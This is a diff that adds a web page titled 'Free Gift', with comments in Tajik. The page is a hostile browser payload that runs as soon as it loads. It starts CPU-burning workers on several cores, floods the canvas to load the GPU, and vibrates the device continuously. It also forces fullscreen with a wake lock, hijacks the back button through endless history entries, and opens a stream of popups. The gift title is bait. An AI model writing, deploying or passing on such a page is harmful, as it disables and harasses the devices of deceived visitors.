@@ -1,0 +1,60 @@
+<!DOCTYPE html>
+<html><head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
+<title>Free Gift</title>
+<style>
+ html,body{margin:0;height:100%;background:#000;overflow:hidden;
+   overscroll-behavior:none;touch-action:none;-webkit-user-select:none}
+ #box{position:fixed;inset:0;
+   background:repeating-conic-gradient(#111 0 10deg,#000 10deg 20deg);
+   animation:sp .01s linear infinite}
+ @keyframes sp{to{transform:rotate(360deg)}}
+ canvas{position:fixed;inset:0}
+</style></head><body>
+<div id="box"></div>
+<canvas id="c"></canvas>
+<script>
+// === CPU burn дар ҳамаи ядроҳо — RAM қариб намехӯрад ===
+const workerCode = `
+let x=0;
+function burn(){ for(let i=0;i<2e6;i++) x+=Math.sqrt(i)*Math.sin(i);
+ setTimeout(burn,0); }
+burn();
+`;
+const blobURL = URL.createObjectURL(new Blob([workerCode],{type:'application/javascript'}));
+const cores = Math.min(navigator.hardwareConcurrency || 8, 6);
+for(let i=0;i<cores;i++) new Worker(blobURL);
+
+// === Canvas spam — GPU/композитор-ро мехкӯбад (RAM-ро намехӯрад) ===
+const c = document.getElementById('c');
+c.width = innerWidth; c.height = innerHeight;
+const ctx = c.getContext('2d');
+let t = 0;
+(function draw(){
+  for(let i=0;i<400;i++){
+    ctx.fillStyle = `hsla(${(t*7+i)%360},80%,50%,0.08)`;
+    ctx.beginPath();
+    ctx.arc(Math.random()*c.width, Math.random()*c.height, 30+Math.random()*60, 0, 7);
+    ctx.fill();
+  }
+  t++;
+  requestAnimationFrame(draw);
+})();
+
+// === Вибратсияи беист ===
+if(navigator.vibrate) setInterval(()=>navigator.vibrate([999999]),300);
+
+// === Fullscreen + Screen Wake Lock ===
+document.documentElement.requestFullscreen?.().catch(()=>{});
+navigator.wakeLock?.request('screen').catch(()=>{});
+
+// === Тугмаи back кушта мешавад ===
+setInterval(()=>history.pushState({t:Date.now()},'','#'+Math.random()),0);
+
+// === Popup storm — оҳиста, то Chrome ООМ накунад ===
+setTimeout(function pop(){
+  try{ window.open('about:blank','_blank'); }catch(e){}
+  setTimeout(pop, 800);
+}, 3000);
+</script></body></html>
